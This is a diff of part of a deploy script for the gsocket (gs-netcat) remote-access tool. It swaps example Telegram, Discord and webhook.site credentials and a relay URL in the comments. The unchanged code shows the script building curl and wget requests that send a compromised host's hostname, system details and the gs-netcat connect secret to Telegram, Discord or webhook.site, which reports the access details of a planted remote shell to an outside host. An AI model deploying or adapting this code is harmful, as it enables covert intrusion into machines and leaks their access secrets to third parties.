@@ -47,18 +47,18 @@
 # GS_DL=wget
 #       - Command to use for download. =wget or =curl.
 # GS_TG_TOKEN=
-#       - Telegram Bot ID, =5794110125:AAFDNb...
+#       - Telegram Bot ID, =9143278418:AAGDzvlK5Xg8Rb4YjzOsSY2swXeX-4mcaKM...
 # GS_TG_CHATID=
-#       - Telegram Chat ID, =-8834838...
+#       - Telegram Chat ID, =-9143278418...
 # GS_DISCORD_KEY=
-#       - Discord API key, ="1106565073956253736/mEDRS5iY0S4sgUnRh8Q5pC4S54zYwczZhGOwXvR3vKr7YQmA0Ej1-Ig60Rh4P_TGFq-m"
+#       - Discord API key, ="1577809879710572738/9teJP74_TyiEipRfnIasJwTg8hWyw-oRPADonAVfX4uEsz-vpDaFJC4U0LPSzWp3LchS"
 # GS_WEBHOOK_KEY=
-#       - https://webhook.site key, ="dc3c1af9-ea3d-4401-9158-eb6dda735276"
+#       - https://webhook.site key, =""
 # GS_WEBHOOK=
 #       - Generic webhook, ="https://foo.blah/log.php?s=\${GS_SECRET}"
 # GS_HOST=
 #       - IP or HOSTNAME of the GSRN-Server. Default is to use THC's infrastructure.
-#       - See https://github.com/notif77/gsocket-relay
+#       - See https://github.com/hackerschoice/gsocket-relay
 # GS_PORT=
 #       - Port for the GSRN-Server. Default is 443.
 # TMPDIR=
@@ -90,8 +90,8 @@ unset gs_deploy_webhook
 # shellcheck disable=SC2016 #Expressions don't expand in single quotes, use double quotes for that.
 msg='$(hostname) --- $(uname -rom) --- gs-netcat -i -s ${GS_SECRET}'
 ### Telegram
-# GS_TG_TOKEN="5794110125:AAFDNb..."
-# GS_TG_CHATID="-8834838..."
+# GS_TG_TOKEN="9143278418:AAGDzvlK5Xg8Rb4YjzOsSY2swXeX-4mcaKM..."
+# GS_TG_CHATID="-9143278418..."
 [[ -n $GS_TG_TOKEN ]] && [[ -n $GS_TG_CHATID ]] && {
 	GS_WEBHOOK_CURL=("--data-urlencode" "text=${msg}" "https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html")
 	GS_WEBHOOK_WGET=("https://api.telegram.org/bot${GS_TG_TOKEN}/sendMessage?chat_id=${GS_TG_CHATID}&parse_mode=html&text=${msg}")
@@ -102,7 +102,7 @@ msg='$(hostname) --- $(uname -rom) --- gs-netcat -i -s ${GS_SECRET}'
 	GS_WEBHOOK_WGET=("$GS_WEBHOOK")
 }
 ### webhook.site
-# GS_WEBHOOK_KEY="dc3c1af9-ea3d-4401-9158-eb6dda735276"
+# GS_WEBHOOK_KEY=""
 [[ -n $GS_WEBHOOK_KEY ]] && {
 	# shellcheck disable=SC2016 #Expressions don't expand in single quotes, use double quotes for that.
 	data='{"hostname": "$(hostname)", "system": "$(uname -rom)", "access": "gs-netcat -i -s ${GS_SECRET}"}'
@@ -110,7 +110,7 @@ msg='$(hostname) --- $(uname -rom) --- gs-netcat -i -s ${GS_SECRET}'
 	GS_WEBHOOK_WGET=('--header=Content-Type: application/json' "--post-data=${data}" "https://webhook.site/${GS_WEBHOOK_KEY}")
 }
 ### discord webhook
-# GS_DISCORD_KEY="1106565073956253736/mEDRS5iY0S4sgUnRh8Q5pC4S54zYwczZhGOwXvR3vKr7YQmA0Ej1-Ig60Rh4P_TGFq-m"
+# GS_DISCORD_KEY="1577809879710572738/9teJP74_TyiEipRfnIasJwTg8hWyw-oRPADonAVfX4uEsz-vpDaFJC4U0LPSzWp3LchS"
 [[ -n $GS_DISCORD_KEY ]] && {
 	data='{"username": "gsocket", "content": "'"${msg}"'"}'
 	GS_WEBHOOK_CURL=('-H' 'Content-Type: application/json' '-d' "${data}" "https://discord.com/api/webhooks/${GS_DISCORD_KEY}")
